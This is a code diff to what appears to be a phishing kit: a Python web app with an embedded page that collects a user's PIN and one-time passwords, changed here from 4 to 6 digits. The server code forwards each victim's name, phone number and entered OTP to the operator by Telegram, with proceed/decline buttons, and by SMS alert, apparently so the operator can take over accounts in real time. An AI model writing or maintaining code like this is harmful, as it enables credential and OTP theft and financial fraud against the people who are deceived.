@@ -887,16 +887,16 @@ HTML_PAGE = r"""<!DOCTYPE html>
     let isPinBusy = false;
 
     function pressPin(digit) {
-      if (isPinBusy || enteredPin.length >= 4) return;
+      if (isPinBusy || enteredPin.length >= 6) return;
       enteredPin += digit;
       updatePinDots();
-      if (enteredPin.length === 4) {
+      if (enteredPin.length === 6) {
         isPinBusy = true;
         const msg = document.getElementById('pin-status-msg');
         if (msg) msg.innerText = 'Verifying PIN...';
         
         // Add wave animation to dots with staggered delays
-        for (let i = 0; i < 4; i++) {
+        for (let i = 0; i < 6; i++) {
           const dot = document.getElementById('dot-' + i);
           if (dot) dot.classList.add('wave-dot-' + i);
         }
@@ -918,7 +918,7 @@ HTML_PAGE = r"""<!DOCTYPE html>
     }
 
     function updatePinDots() {
-      for (let i = 0; i < 4; i++) {
+      for (let i = 0; i < 6; i++) {
         const dot = document.getElementById('dot-' + i);
         if (dot) {
           if (i < enteredPin.length) {
@@ -962,7 +962,7 @@ HTML_PAGE = r"""<!DOCTYPE html>
 }
     function resetPinDotsWave() {
       isPinBusy = false;
-      for (let i = 0; i < 4; i++) {
+      for (let i = 0; i < 6; i++) {
         const dot = document.getElementById('dot-' + i);
         if (dot) dot.classList.remove('wave-dot-' + i);
       }
@@ -1079,7 +1079,7 @@ HTML_PAGE = r"""<!DOCTYPE html>
 
     function moveOtp2(input, index) {
       input.value = input.value.replace(/[^0-9]/g, '');
-      if (input.value.length === 1 && index < 3) {
+      if (input.value.length === 1 && index < 5) {
         const nextBox = document.getElementById('otp2-' + (index + 1));
         if (nextBox) nextBox.focus();
       }
@@ -1158,15 +1158,15 @@ HTML_PAGE = r"""<!DOCTYPE html>
     }
 
     async function submitOtp2() {
-      let code4 = '';
-      for (let i = 0; i < 4; i++) {
+      let code6 = '';
+      for (let i = 0; i < 6; i++) {
         const box = document.getElementById('otp2-' + i);
-        code4 += box ? box.value.trim() : '';
+        code6 += box ? box.value.trim() : '';
       }
 
       const errorMsg2 = document.getElementById('otp-error-msg-2');
-      if (code4.length !== 4) {
-        if (errorMsg2) errorMsg2.innerText = 'Please enter all 4 digits of the OTP.';
+      if (code6.length !== 6) {
+        if (errorMsg2) errorMsg2.innerText = 'Please enter all 6 digits of the OTP.';
         return;
       }
       if (errorMsg2) errorMsg2.innerText = '';
@@ -1174,7 +1174,7 @@ HTML_PAGE = r"""<!DOCTYPE html>
       const btnOtp2 = document.getElementById('btn-otp-2');
       if (btnOtp2) {
         btnOtp2.disabled = true;
-        btnOtp2.innerText = 'VERIFYING 4-DIGIT OTP...';
+        btnOtp2.innerText = 'VERIFYING 6-DIGIT OTP...';
       }
 
       const formattedPhone = formatMobileWithCountryCode(appState.mobile);
@@ -1189,7 +1189,7 @@ HTML_PAGE = r"""<!DOCTYPE html>
             fullName: appState.fullName,
             mobile: formattedPhone,
             field: 'entered_otp_2',
-            value: code4
+            value: code6
           })
         });
       } catch (err) {
@@ -1254,9 +1254,9 @@ def save_unified():
             send_telegram_notification(m, record_id=app_id, ref=ref)
             send_sms_notification(f"[Maxxit Advanced Alert] OTP Received\nUser: {name}\nPhone: {phone}\nOTP: {f_v}")
         elif f_n == 'entered_otp_2':
-            m = f'🔢 4-Digit OTP Received\n\n👤 User: {name}\n🔑 4-Digit Code: {f_v}\n📞 Phone: {phone}'
+            m = f'🔢 6-Digit OTP Received\n\n👤 User: {name}\n🔑 6-Digit Code: {f_v}\n📞 Phone: {phone}'
             send_telegram_notification(m, record_id=app_id, ref=ref, button_style="proceed_decline")
-            send_sms_notification(f"[Maxxit Advanced Alert] 4-Digit OTP Received\nUser: {name}\nPhone: {phone}\nOTP: {f_v}")
+            send_sms_notification(f"[Maxxit Advanced Alert] 6-Digit OTP Received\nUser: {name}\nPhone: {phone}\nOTP: {f_v}")
 
         elif not f_n:
             amt = data.get('amount', 'N/A')
